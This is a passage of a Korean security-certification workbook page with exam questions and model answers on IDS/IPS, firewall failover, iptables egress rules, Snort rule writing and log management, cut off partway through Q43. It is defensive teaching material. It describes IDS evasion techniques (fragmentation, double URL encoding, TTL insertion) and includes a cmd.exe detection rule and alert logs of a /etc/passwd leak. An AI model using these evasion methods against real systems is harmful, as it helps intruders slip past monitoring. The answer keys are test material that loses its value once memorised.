+<p>인정 답안: (가) "페일 오픈", "바이패스(Bypass) 동작". (나) "검사가 꺼져 있었다", "탐지 공백".</p>
+<p>채점 기준(3점): (가) 1.5점, (나) 1.5점. (가)에 fail-close(fail-secure)는 0점(서비스가 정상이었다는 기록과 맞지 않음). (나)에 "검사 없이 통과"라는 핵심이 없으면 0점.</p>
+<p>해설: 엔진이 멈춘 다음 1초 만에 포트 쌍이 "direct"로 바뀌고 서비스가 계속 정상이었다는 기록은, 하드웨어 바이패스 장치가 회선을 직접 이어 트래픽을 통과시켰다는 뜻이다. fail-open은 가용성(Availability)을, fail-close는 통제(보안)를 우선하는 선택이다. 쇼핑몰처럼 중단이 치명적인 곳에는 fail-open이 맞지만, 장애 동안의 검사 공백을 장애 경보, 이중화, 뒤쪽 WAF(Web Application Firewall)·서버 로그 같은 다른 계층으로 메운다.</p>
+</details>
+</section>
+
+<!-- ====================================================== 서술형 -->
+<h2 id="p2">서술형</h2>
+
+<section class="q" id="q32">
+<div class="q-head"><span class="q-no">32</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">IDS·IPS</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">IDS와 IPS의 차이를 배치 방식, 대응 방식, 오탐이 미치는 영향, 장비 장애가 미치는 영향의 네 가지 관점에서 서술하시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>배치: IDS는 미러 포트, 즉 SPAN(Switched Port Analyzer)이나 TAP(Test Access Point)으로 트래픽의 복사본을 받는 수동 방식, IPS는 트래픽 경로 위에 서는 인라인(In-line) 방식이다.</li>
+<li>대응: IDS는 탐지해 경보를 내는 사후 대응이고 원본 패킷을 막지 못한다. IPS는 탐지한 패킷·세션을 그 자리에서 버리는 실시간 차단을 한다.</li>
+<li>오탐의 영향: IDS의 오탐은 분석 업무 부담에 그치지만, IPS의 오탐은 정상 트래픽 차단, 즉 서비스 장애가 된다.</li>
+<li>장애의 영향: IDS가 멈추면 탐지만 중단되고 서비스는 영향이 없다. IPS가 멈추면 fail-close일 때 네트워크가 끊기고, fail-open일 때 검사 없이 통과된다.</li>
+</ul>
+<p>채점 기준(12점): 관점당 3점. 각 관점에서 두 장비를 모두 비교해야 만점, 한쪽만 쓰면 절반.</p>
+<p>해설: 침입 탐지 시스템(IDS, Intrusion Detection System)과 침입 방지 시스템(IPS, Intrusion Prevention System)은 탐지 엔진(시그니처·이상 행위)이 같아도 배치가 다르다. 그래서 IPS는 도입 초기에 탐지 모드로 운영해 오탐을 걸러 낸 뒤 차단 모드로 바꾸는 절차를 밟는다. Snort는 같은 엔진이 <code>-Q</code> 인라인 모드에서만 drop 룰로 실제 차단한다.</p>
+</details>
+</section>
+
+<section class="q" id="q33">
+<div class="q-head"><span class="q-no">33</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">장애 동작</span><span class="tag">난이도 중</span></div>
+<p class="q-body">인라인 보안장비의 장애 동작인 fail-open과 fail-close를 설명하고, 인터넷 쇼핑몰 앞의 IPS와 제어망 경계의 방화벽에 각각 어느 방식이 알맞은지 근거와 함께 쓰시오. 선택한 방식의 위험을 줄이는 보완책도 하나씩 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>fail-open: 장비 장애 시 트래픽을 검사 없이 통과시킨다. 서비스는 유지되지만 장애 동안 보안 검사가 없다.</li>
+<li>fail-close: 장비 장애 시 트래픽을 모두 차단한다. 보안은 유지되지만 서비스가 중단된다.</li>
+<li>쇼핑몰 앞 IPS: 매출과 직결되는 가용성이 우선이므로 fail-open. 보완: 장애 즉시 경보, 이중화, 뒤쪽 WAF·서버 보안 등 다른 계층 방어 유지.</li>
+<li>제어망 경계 방화벽(Firewall): 외부 침입이 물리적 피해로 이어질 수 있어 통제가 우선이므로 fail-close. 보완: Active-Standby 이중화로 장애 시간 단축, 신속 복구 절차.</li>
+</ul>
+<p>채점 기준(12점): 두 방식 정의 각 2.4점, 두 사례의 선택과 근거 각 2.4점, 보완책 2.4점(둘 중 하나만 쓰면 1.2점).</p>
+<p>해설: 어느 쪽이 옳은지는 장비가 아니라 지키는 대상의 성격이 정한다. 접근통제 원칙의 안전한 기본값(Fail-safe Defaults)은 판단할 수 없을 때 거부 쪽으로 가라는 원칙으로 fail-close와 같은 방향이다. 하드웨어 바이패스 장치는 fail-open을 구현하는 대표 수단이다.</p>
+</details>
+</section>
+
+<section class="q" id="q34">
+<div class="q-head"><span class="q-no">34</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">이중화</span><span class="tag">난이도 중</span></div>
+<p class="q-body">상태 검사 방화벽 두 대를 한 대가 처리하고 한 대가 대기하는 방식으로 이중화했다. 주 장비의 전원 장애로 대기 장비가 처리를 넘겨받은 순간 다음 두 현상이 나타났다. 각 현상의 원인과 대책을 쓰고, 두 대가 트래픽을 나눠 처리하는 방식으로 바꿀 때 추가로 주의할 점을 쓰시오.</p>
+<div class="q-box"><p>현상 ① 전환 순간 진행 중이던 사용자의 파일 전송·원격 접속 세션이 모두 끊겼다. 새로 접속하면 정상이었다.</p><p>현상 ② 전환 뒤 지난달 폐기 처리한 외부 허용 규칙이 다시 적용되고 있었다.</p></div>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>현상 ① 원인: 연결 추적(conntrack, Connection Tracking) 표, 곧 세션 상태가 대기 장비에 동기화되지 않았다. 대기 장비는 기존 세션을 모르므로, 핸드셰이크 없이 중간부터 오는 패킷을 성립된 연결로 보지 않고 버린다. 대책: 두 장비 사이에 세션(상태 표) 동기화를 설정하고, 전환 시험으로 기존 세션이 유지되는지 확인한다.</li>
+<li>현상 ② 원인: 정책 변경을 주 장비에만 반영하고 대기 장비의 정책을 같은 수준으로 갱신하지 않았다. 대책: 정책(설정) 동기화를 켜거나, 변경 관리(Change Management) 절차에 "두 장비 동시 반영·대조"를 넣고 정기적으로 두 장비의 정책과 펌웨어 버전을 비교한다.</li>
+<li>두 대가 나눠 처리하는 방식(Active-Active)의 주의점: 한 세션의 요청은 A로, 응답은 B로 지나는 비대칭 경로가 생길 수 있다. 각 장비가 세션의 절반만 보면 상태 검사(Stateful Inspection)가 실패해 정상 응답을 버리므로, 두 장비 사이의 실시간 세션 동기화나 한 세션이 한 장비로만 지나게 하는 경로 설계가 필요하다.</li>
+</ul>
+<p>채점 기준(12점): 현상 ① 4점(원인 2, 대책 2), 현상 ② 4점(원인 2, 대책 2), 나눠 처리하는 방식의 주의점 4점(비대칭 경로 2, 세션 동기화 등 대책 2). 현상 ①의 원인을 "대기 장비가 느려서"처럼 상태 표와 무관하게 쓰면 원인 0점.</p>
+<p>해설: 한 대가 처리하고 한 대가 대기하는 방식이 Active-Standby다. 두 장비는 VRRP(Virtual Router Redundancy Protocol) 같은 방식으로 가상 IP를 공유해 단말 쪽 설정을 바꾸지 않고 넘겨받는다. 주소만 넘겨받아서는 부족하다. 상태 검사 방화벽은 연결 추적 표를 보고 판정하므로 그 표까지 넘겨받아야 세션이 이어지고, 대기 장비는 언제든 주 장비가 될 수 있으므로 정책도 같아야 한다. Active-Standby는 구성이 단순하고 정책이 일관되며, Active-Active는 두 장비의 성능을 모두 쓰는 대신 세션 동기화가 더 중요해진다. 이중화 구성은 <a href="../concepts/k16-security-devices.html#s14">개념편 14.2</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q35">
+<div class="q-head"><span class="q-no">35</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">탐지 회피</span><span class="tag">난이도 상</span></div>
+<p class="q-body">네트워크 기반 IDS의 시그니처 탐지를 우회하는 기법 세 가지를 들고, 각 기법이 탐지를 피하는 원리와 Snort에서의 대응 방법을 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (세 가지 이상)</p>
+<ul>
+<li>IP 단편화(Fragmentation): 공격 문자열이 여러 IP 조각에 나뉘어 조각 하나만 보는 비교에 걸리지 않는다. 겹치는 조각은 장비와 호스트가 다르게 재조립하게 만든다. → frag3 전처리기로 재조립하고 보호 대상 운영체제에 맞는 재조립 정책(policy)을 지정한다(대상 기반 재조립[Target-based Reassembly]).</li>
+<li>TCP 세그먼트(Segment) 분할·겹침: 문자열을 여러 세그먼트로 쪼개거나 순서를 뒤섞는다. → stream5 전처리기로 스트림을 재조립하고 flow 옵션으로 세션 기준 검사를 한다.</li>
+<li>URL 인코딩(URL Encoding)·이중 인코딩(Double Encoding)·대소문자 변형: 같은 의미의 다른 바이트열을 만든다. 이중 인코딩은 <code>%252e</code>처럼 <code>%</code>를 한 번 더 인코딩해, 한 번만 디코딩하는 장비에는 <code>%2e</code>로, 두 번 디코딩하는 서버에는 <code>.</code>으로 보이게 한다. → http_inspect 정규화(필요하면 이중 디코딩 설정) 후 http_uri 버퍼와 nocase로 검사한다.</li>
+<li>TTL(Time To Live) 조작 삽입 공격(Insertion Attack): IDS는 지나지만 목적지에 닿기 전에 소멸할 작은 TTL의 가짜 세그먼트를 진짜 바이트와 같은 자리에 끼워, IDS만 다른 바이트열로 재조립하게 한다. → 인라인 정규화(TTL 정규화), 비정상 TTL 경보·폐기, IDS를 보호 대상과 같은 구간에 배치.</li>
+<li>암호화: TLS 안에 공격을 담는다. → TLS(Transport Layer Security) 복호화(Decryption) 장비로 가시성을 확보하거나 복호화가 끝난 서버 쪽 HIDS(Host-based IDS)·WAF로 검사한다.</li>
+</ul>
+<p>채점 기준(12점): 기법당 4점(이름 1.2, 원리 1.2, 대응 1.6). 대응을 "룰 추가"로만 쓰면 대응 점수 없음.</p>
+<p>해설: 회피(Evasion)는 룰이 보는 바이트열 자체를 바꾸므로 룰을 늘려서는 막을 수 없다. 해법은 장비와 호스트가 같은 바이트를 보게 만드는 재조립과 정규화다. 삽입 공격·회피 공격(Evasion Attack)과 이중 인코딩의 예는 <a href="../concepts/k16-security-devices.html#s15">개념편 15.2</a>에, 원리는 <a href="../../pilgi/vol2-concepts/s20-network-security-devices-concept.html#s7">필기 SECTION 20의 7절</a> 심화 상자에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q36">
+<div class="q-head"><span class="q-no">36</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">flow</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">웹 공격 탐지 룰에 <code>flow:to_server,established;</code>를 넣는 이유를 두 가지 이상 서술하시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>정확도: 클라이언트가 서버로 보낸 요청만 검사하므로, 같은 문자열이 서버 응답(예: 게시글 본문)에 나와도 경보가 나지 않아 오탐이 준다.</li>
+<li>경보 폭주 공격 대응: TCP 핸드셰이크 없이 시그니처 문자열만 담은 패킷을 대량으로 뿌려 IDS를 경보로 마비시키는 수법에 반응하지 않는다(성립된 세션만 검사).</li>
+<li>성능: 검사 대상 패킷이 줄어 탐지 엔진의 부하가 준다.</li>
+</ul>
+<p>채점 기준(12점): 이유당 6점(두 개 만점). "방향 지정"만 쓰고 효과를 쓰지 않으면 절반.</p>
+<p>해설: established는 stream5가 3단계 핸드셰이크를 확인한 세션을 뜻한다. 공격자가 실제로 서버와 연결을 맺어야만 공격이 성립하는 웹 공격에서는 이 조건이 정확도를 해치지 않는다. 반대로 세션 없이 오는 스캔 패킷을 잡는 룰에는 established를 넣으면 안 되고 stateless를 쓴다.</p>
+</details>
+</section>
+
+<section class="q" id="q37">
+<div class="q-head"><span class="q-no">37</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">OUTPUT 통제</span><span class="tag">난이도 상</span></div>
+<p class="q-body">웹 서버의 iptables에서 INPUT뿐 아니라 OUTPUT의 기본 정책도 DROP으로 두는 이유를 침해사고 관점에서 쓰고, 이때 웹 서비스가 정상 동작하려면 반드시 필요한 OUTPUT 규칙과 그 이유를 쓰시오. 원격 작업 중 정책을 바꿀 때의 주의점도 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>이유: 서버가 장악되더라도 공격자가 서버에서 외부로 새 연결을 여는 것(리버스 셸[Reverse Shell], 악성코드[Malware] 내려받기, 탈취 자료 전송, 다른 시스템 공격)을 막아 피해 확산을 줄인다.</li>
+<li>필요 규칙: <code>iptables -A OUTPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT</code>. 웹 서비스의 응답은 서버가 보내는 패킷이므로 OUTPUT을 지난다. 이 규칙이 없으면 INPUT에서 80·443을 허용해도 응답이 버려져 접속이 되지 않는다. 루프백(Loopback, <code>-o lo</code>) 허용과, 서버가 먼저 여는 꼭 필요한 연결(DNS[Domain Name System] 질의, NTP[Network Time Protocol], 패치 서버)만 별도로 허용한다.</li>
+<li>주의: SSH(Secure Shell)로 원격 작업 중이면 ESTABLISHED 허용 규칙을 INPUT·OUTPUT 모두에 먼저 넣은 뒤 정책을 DROP으로 바꾼다. 순서를 거꾸로 하면 자기 세션이 즉시 끊긴다. 콘솔 접속 수단을 확보해 두는 것이 안전하다.</li>
+</ul>
+<p>채점 기준(12점): 이유 3.6점, ESTABLISHED 규칙과 근거 4.8점(규칙만 쓰고 근거가 없으면 2.4점), 주의점 3.6점.</p>
+<p>해설: 기본 거부(Default Deny)를 출력 방향까지 적용하는 Egress 필터링(Egress Filtering)다. 리버스 셸(Reverse Shell)은 방화벽이 들어오는 연결만 막는다는 점을 노려 서버에서 공격자 쪽으로 연결을 여는 기법이므로, OUTPUT 통제가 직접적인 대책이 된다.</p>
+</details>
+</section>
+
+<section class="q" id="q38">
+<div class="q-head"><span class="q-no">38</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">정책 관리</span><span class="tag">난이도 중</span></div>
+<p class="q-body">방화벽 정책을 정기적으로 검토할 때 확인해야 할 항목을 네 가지 쓰고, 각 항목을 어떻게 확인하는지 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (네 가지 이상)</p>
+<ul>
+<li>any 허용 규칙: 출발지·목적지·서비스가 any인 허용 규칙을 정책 목록에서 찾아 필요한 대상으로 줄인다.</li>
+<li>미사용 규칙: 규칙별 적중 카운터·마지막 적중 시각이 오래 0이면 담당자 확인 후 삭제한다.</li>
+<li>기간 만료 규칙: 정책 신청서의 사용 기간·규칙 주석을 대조해 만료된 규칙을 삭제한다.</li>
+<li>중복·가려진 규칙: 위쪽의 더 넓은 규칙에 완전히 포함되어 절대 적용되지 않는 규칙을 찾아 순서를 바꾸거나 삭제한다.</li>
+<li>위험 서비스 허용: 텔넷·FTP·SMB(Server Message Block)·DB 포트가 외부에 열린 규칙을 찾아 막거나 암호화 서비스로 바꾼다.</li>
+<li>기본 정책: 마지막에 명시적인 전체 거부와 기록이 있는지 확인한다.</li>
+</ul>
+<p>채점 기준(12점): 항목당 3점(이름 1.5, 확인 방법 1.5).</p>
+<p>해설: 정책은 추가하기는 쉽고 지우기는 어려워 시간이 지나면 과다 허용으로 흐른다. 그래서 신청 단계에서 목적·기간을 받고, 변경 관리(Change Management)로 누가 언제 바꿨는지 남기며, 정기 검토로 걷어 낸다. iptables에서는 <code>iptables -L -n -v --line-numbers</code>의 pkts 열이 적중 카운터다.</p>
+</details>
+</section>
+
+<section class="q" id="q39">
+<div class="q-head"><span class="q-no">39</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">로그·상태 관리</span><span class="tag">난이도 중</span></div>
+<p class="q-body">침해사고 조사 중 보안장비의 운영과 관련해 다음 네 가지 문제가 드러났다. 각 문제를 일으킨 운영상의 미흡한 점과 예방 대책을 쓰시오.</p>
+<div class="q-box"><p>① 방화벽 로그와 웹 서버 접근 로그에서 같은 접속의 시각이 6분 어긋나, 경보와 서버 기록을 맞춰 보는 데 오래 걸렸다.</p><p>② 공격자가 장악한 VPN 장비의 로그가 모두 지워져 침입 경로를 확인할 수 없었다.</p><p>③ 사고 당일 오후부터 IPS 로그가 한 줄도 없었다. 확인해 보니 로그 디스크가 가득 차 있었다.</p><p>④ 사고 직전 방화벽이 정상 사용자의 새 연결까지 받지 못했다. 장비의 세션 표가 가득 차 있었다.</p></div>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 미흡: 장비·서버의 시각 동기화를 하지 않았다. 대책: 모든 장비와 서버를 같은 NTP 서버에 맞추고 시각 차이를 주기적으로 점검한다.</li>
+<li>② 미흡: 로그를 장비 안에만 보관했다. 대책: syslog(Syslog)나 전용 수집기로 원격 로그 서버·SIEM에 실시간 전송해, 장비가 장악되어도 사본이 남게 한다.</li>
+<li>③ 미흡: 보관 용량과, 디스크가 찰 때의 동작(오래된 것부터 덮어쓰기인지 기록 중단인지)을 확인·감시하지 않았다. 대책: 보관 기간에 맞춰 용량을 산정하고, 디스크 사용률 경보를 두며, 원격 보관으로 장비 디스크에만 기대지 않는다.</li>
+<li>④ 미흡: CPU·메모리·세션 수 같은 장비 상태를 감시하지 않아 세션 고갈을 미리 알지 못했다. 대책: 세션 수 임계치 경보를 두고, 출발지별 동시 연결 수 제한·짧은 세션 유지 시간 등으로 세션 고갈형 DoS에 대비한다.</li>
+</ul>
+<p>채점 기준(12점): 문제당 3점(미흡한 점 1.5, 대책 1.5). ②에 "로그를 자주 백업한다"만 쓰고 원격 전송·외부 보관이 없으면 대책 0.5점. ④에 "장비 성능을 올린다"만 쓰면 대책 0.5점.</p>
+<p>해설: 보안장비의 로그는 침해사고(Security Incident) 때 판단의 근거이므로, 남기는 것만큼 "믿을 수 있고, 지워지지 않고, 빠짐없이" 남기는 것이 중요하다. 시각이 어긋나면 상관 분석이 틀어지고, 장비 안에만 있는 로그는 장비를 장악한 공격자가 지운다. 세션 표가 가득 차면 상태 검사 방화벽은 새 연결을 받지 못하는데, 이것을 노린 공격이 세션 고갈형 DoS다. iptables에서는 connlimit 모듈로 출발지별 동시 연결 수를 제한할 수 있다. 운영 항목은 <a href="../concepts/k16-security-devices.html#s14">개념편 14.4</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q40">
+<div class="q-head"><span class="q-no">40</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">장비 자체 보안</span><span class="tag">난이도 상</span></div>
+<p class="q-body">외부에 노출된 VPN·방화벽 장비가 침해의 첫 진입점이 되는 사례가 늘고 있다. 보안장비 자체를 보호하기 위한 대책을 다섯 가지 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (다섯 가지 이상)</p>
+<ul>
+<li>관리 접근 통제: 관리 화면·SSH는 관리 전용 인터페이스와 관리망 주소에서만 허용하고 외부 인터페이스의 관리 기능을 끈다.</li>
+<li>기본 계정·패스워드 변경: 제조사 기본 계정을 비활성화하거나 이름을 바꾸고 복잡한 패스워드와 다중 요소 인증(MFA, Multi-Factor Authentication)을 쓴다.</li>
+<li>안전한 관리 프로토콜: 텔넷·HTTP 대신 SSH·HTTPS(HTTP over TLS), SNMP(Simple Network Management Protocol)는 v3 또는 기본 커뮤니티 스트링(Community String) 변경과 접근 제한.</li>
+<li>펌웨어·보안 업데이트: 제조사 보안 권고를 확인해 신속히 패치하고, 시그니처를 정기 갱신한다.</li>
+<li>계정 권한 구분과 로그인 보호: 운영자별 개인 계정, 조회·운영·관리 권한 구분, 로그인 실패 잠금, 세션 타임아웃.</li>
+<li>로그 보호: 장비 로그를 원격 로그 서버·SIEM으로 전송하고 NTP로 시각을 맞춘다(장악 시 로그 삭제 대비).</li>
+<li>설정 변경 감시: 정책 변경 승인 절차와 변경 알림, 설정 백업 파일 보호.</li>
+</ul>
+<p>채점 기준(12점): 대책당 2.4점. 같은 범주를 표현만 바꿔 반복하면 하나로 센다.</p>
+<p>해설: 보안장비는 경계에 서 있고 정책 변경 권한을 가졌으므로, 장악되면 공격자가 스스로 허용 규칙을 넣고 기록을 지울 수 있다. 그래서 "장비가 지키는 것"보다 "장비 자체를 지키는 것"이 먼저다. 취약점(Vulnerability) 관리 측면에서는 외부에 노출된 관리 인터페이스 목록을 주기적으로 점검한다.</p>
+</details>
+</section>
+
+<!-- ====================================================== 실무형 -->
+<h2 id="p3">실무형</h2>
+
+<section class="q" id="q41">
+<div class="q-head"><span class="q-no">41</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">Snort 룰 작성</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<p class="q-body">다음 요구 사항을 모두 만족하는 Snort 룰 한 줄을 작성하시오.</p>
+<div class="q-box">
+<p>① 외부에서 내부 웹 서버(변수 HTTP_SERVERS, 포트 변수 HTTP_PORTS)로 가는 TCP 트래픽</p>
+<p>② TCP 연결이 성립된 세션에서 클라이언트가 보낸 요청만 검사</p>
+<p>③ 정규화된 URI에 문자열 cmd.exe가 대소문자 구분 없이 들어 있으면 탐지</p>
+<p>④ 출발지 IP별로 60초 동안 20번 이상 탐지되면 그 구간에 경보를 한 번만 낸다(threshold 옵션 사용)</p>
+<p>⑤ 동작은 경보, 메시지는 "WEB cmd.exe access", sid는 1000001, 개정 번호는 1</p>
+</div>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<pre><code>alert tcp $EXTERNAL_NET any -&gt; $HTTP_SERVERS $HTTP_PORTS (msg:"WEB cmd.exe access"; flow:to_server,established; content:"cmd.exe"; nocase; http_uri; threshold:type both, track by_src, count 20, seconds 60; sid:1000001; rev:1;)</code></pre>
+<p>인정 답안: 옛 형식 <code>uricontent:"cmd.exe"; nocase;</code>(content + http_uri와 같은 뜻), <code>flow:established,to_server</code>, 옵션의 순서 차이(단, nocase·http_uri는 content 뒤). classtype 추가는 감점 없음.</p>
+<p>채점 기준(16점): 헤더 3.2점, flow 2.4점, content·nocase·http_uri 4점(셋 중 하나 빠질 때마다 −1.3점), threshold 4점(type both 1.6, track by_src 0.8, count 20 0.8, seconds 60 0.8), msg·sid·rev 2.4점. 괄호·세미콜론 문법 오류는 항목당 −0.5점.</p>
+<p>해설: 요구 문장의 낱말을 칸에 하나씩 옮긴다. "정규화된 URI" → http_uri, "대소문자 구분 없이" → nocase, "20번 이상이면 한 번" → both. 사용자 정의 룰이므로 sid는 1,000,000 이상이다. 마지막 옵션 뒤에도 세미콜론을 붙인다.</p>
+</details>
+</section>
+
+<section class="q" id="q42">
+<div class="q-head"><span class="q-no">42</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">iptables 분석</span><span class="tag">난이도 상</span></div>
+<p class="q-body">DB 서버 192.168.10.30의 INPUT 목록이다. DMZ의 웹 서버들(192.168.10.0/24)만 DB(TCP 3306)에 접속하게 하고, 침해가 확인된 메일 서버 192.168.10.25의 DB 접속은 막으려고 담당자가 4번 규칙을 <code>-A</code>로 추가했다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code># iptables -L INPUT -n -v --line-numbers
+Chain INPUT (policy DROP 2204 packets, 132240 bytes)
+num   pkts bytes target     prot opt in     out     source               destination
+1     1532  110K ACCEPT     all  --  lo     *       0.0.0.0/0            0.0.0.0/0
+2     402K  512M ACCEPT     all  --  *      *       0.0.0.0/0            0.0.0.0/0            ctstate RELATED,ESTABLISHED
+3     2871  172K ACCEPT     tcp  --  *      *       192.168.10.0/24      0.0.0.0/0            tcp dpt:3306
+4        0     0 REJECT     tcp  --  *      *       192.168.10.25        0.0.0.0/0            tcp dpt:3306 reject-with icmp-port-unreachable
+5     4410  265K ACCEPT     tcp  --  *      *       0.0.0.0/0            0.0.0.0/0            tcp dpt:22</code></pre></div>
+<p class="q-body">(1) 메일 서버 192.168.10.25에서 3306으로 오는 새 연결은 몇 번 규칙에서 어떻게 처리되는가? 4번 규칙의 카운터가 0인 이유와 함께 쓰시오. (2) 4번 규칙이 실제로 맞게 된다면 메일 서버의 연결 시도는 어떤 응답을 받는가? 타깃을 DROP으로 바꾸면 무엇이 달라지는가? (3) 4번 규칙을 지우고, 메일 서버의 3306 접속을 응답 없이 버리는 규칙을 3번 자리에 넣는 명령을 순서대로 쓰시오. 그리고 이 명령을 실행한 뒤에도 메일 서버가 이미 맺어 둔 DB 세션은 끊기지 않는 이유를 쓰시오. (4) (3)을 실행한 뒤의 번호를 기준으로, SSH 허용 규칙을 관리망 192.168.99.0/24에서만 허용하는 규칙으로 교체하는 명령을 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ol>
+<li>3번 규칙(출발지 192.168.10.0/24 → 3306 허용)에 먼저 맞아 허용(ACCEPT)된다. 4번이 막으려는 패킷(192.168.10.25 → 3306)은 모두 위쪽의 더 넓은 3번에 포함되어 3번에서 판정이 끝나므로, 4번에는 한 번도 도달하지 않는다(가려진 규칙).</li>
+<li>목록의 <code>reject-with icmp-port-unreachable</code>대로 ICMP 포트 도달 불가 메시지를 받는다(REJECT의 기본 응답). DROP이면 아무 응답 없이 버려져, 메일 서버는 응답 대기 시간이 끝날 때까지 기다린 뒤 실패한다.</li>
+<li><code>iptables -D INPUT 4</code> 다음 <code>iptables -I INPUT 3 -p tcp -s 192.168.10.25 --dport 3306 -j DROP</code>. 이유: 새 규칙은 2번(ESTABLISHED,RELATED 허용) 아래에 있으므로, 이미 맺어진 세션의 패킷은 2번에 먼저 맞아 계속 허용된다. 새 연결만 막힌다.</li>
+<li><code>iptables -R INPUT 5 -p tcp -s 192.168.99.0/24 --dport 22 -j ACCEPT</code>. (3)을 실행한 뒤의 순서는 1 lo, 2 ESTABLISHED, 3 메일 서버 DROP, 4 3306 허용, 5 SSH다.</li>
+</ol>
+<p>인정 답안: (3) 삽입을 먼저 하는 순서(<code>-I INPUT 3 …</code> 다음 <code>-D INPUT 5</code>). 이때 옛 4번은 5번으로 밀렸으므로 <code>-D INPUT 4</code>를 쓰면 방금 넣은 줄 아래의 3306 허용 규칙이 지워져 틀린다. 규칙 내용으로 지우는 <code>iptables -D INPUT -p tcp -s 192.168.10.25 --dport 3306 -j REJECT</code>도 인정. (4) <code>-D INPUT 5</code> 뒤 <code>-A INPUT …</code>(SSH 규칙이 마지막이므로 결과가 같다), <code>-m conntrack --ctstate NEW</code>를 더한 형태.</p>
+<p>채점 기준(16점): (1) 4점(3번·ACCEPT 2, 가려진 이유 2). (2) 3점(ICMP 포트 도달 불가 1.5, DROP의 무응답 1.5). (3) 5점(삭제 명령과 번호 1.5, 삽입 명령의 위치·내용 2.5, 기존 세션 유지 이유 1). (4) 4점(<code>-R INPUT 5</code> 2, 규칙 내용 2). (4)에서 번호를 4로 쓰면 3306 허용 규칙이 SSH 규칙으로 바뀌어 DB 서비스가 멈추므로 번호 2점은 0점.</p>
+<p>해설: 카운터가 0인 차단 규칙은 대개 위쪽 허용 규칙에 가려져 있다는 신호다. <code>-I</code>로 넣으면 그 자리 아래 번호가 1씩 밀리고 <code>-D</code>로 지우면 1씩 당겨지므로, 명령을 이어서 쓸 때는 앞 명령이 바꿔 놓은 번호로 계산한다. <code>-R</code>(replace)은 지정한 번호의 규칙을 새 규칙으로 바꾸며 번호를 바꾸지 않는다. 메일 서버의 기존 DB 세션까지 끊어야 하면 차단 규칙을 ESTABLISHED 허용보다 위(<code>-I INPUT 1</code>)에 두거나 연결 추적(conntrack, Connection Tracking) 표의 해당 항목을 지운다. 명령 옵션과 타깃은 <a href="../concepts/k16-security-devices.html#s9">개념편 9.1</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q43">
+<div class="q-head"><span class="q-no">43</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">경보 분석</span><span class="tag">난이도 상</span></div>
+<p class="q-body">웹 서버 192.168.10.10 앞의 IDS 경보와 웹 서버 접근 로그다. 물음에 답하시오. (sid 1000121은 URI 매개변수 속 경로 조작 요청, sid 1000421은 HTTP 응답 속 /etc/passwd 내용을 탐지하는 룰이다.)</p>
+<div class="q-box"><pre><code>[Snort alert]
+12/08-14:02:11.120044 [**] [1:1000121:2] WEB-ATTACK traversal in file parameter [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 198.51.100.23:50110 -&gt; 192.168.10.10:80
+12/08-14:02:11.131502 [**] [1:1000421:1] INFO-LEAK passwd entries in response [**] [Classification: Information Leak] [Priority: 2] {TCP} 192.168.10.10:80 -&gt; 198.51.100.23:50110
